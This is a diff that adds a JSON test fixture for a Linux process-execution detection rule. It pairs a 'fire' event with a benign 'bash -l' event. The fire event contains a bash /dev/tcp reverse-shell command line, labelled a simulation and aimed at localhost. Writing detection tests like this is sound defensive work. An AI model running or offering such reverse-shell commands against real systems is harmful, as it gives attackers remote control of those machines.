@@ -1,0 +1,41 @@
+{
+  "rule": "SIQ-LNX-EXEC-001",
+  "fire": [
+    {
+      "name": "bash /dev/tcp (simulation)",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "root",
+          "process": {
+            "process_name": "sh",
+            "command_line": "sh -c true || bash -i >& /dev/tcp/127.0.0.1/9 0>&1; sleep 2",
+            "parent_name": "bash",
+            "pid": 2100,
+            "ppid": 2000,
+            "process_path": "/usr/bin/sh"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "plain bash",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "root",
+          "process": {
+            "process_name": "bash",
+            "command_line": "bash -l",
+            "parent_name": "bash",
+            "pid": 2100,
+            "ppid": 2000,
+            "process_path": "/usr/bin/bash"
+          }
+        }
+      ]
+    }
+  ]
+}
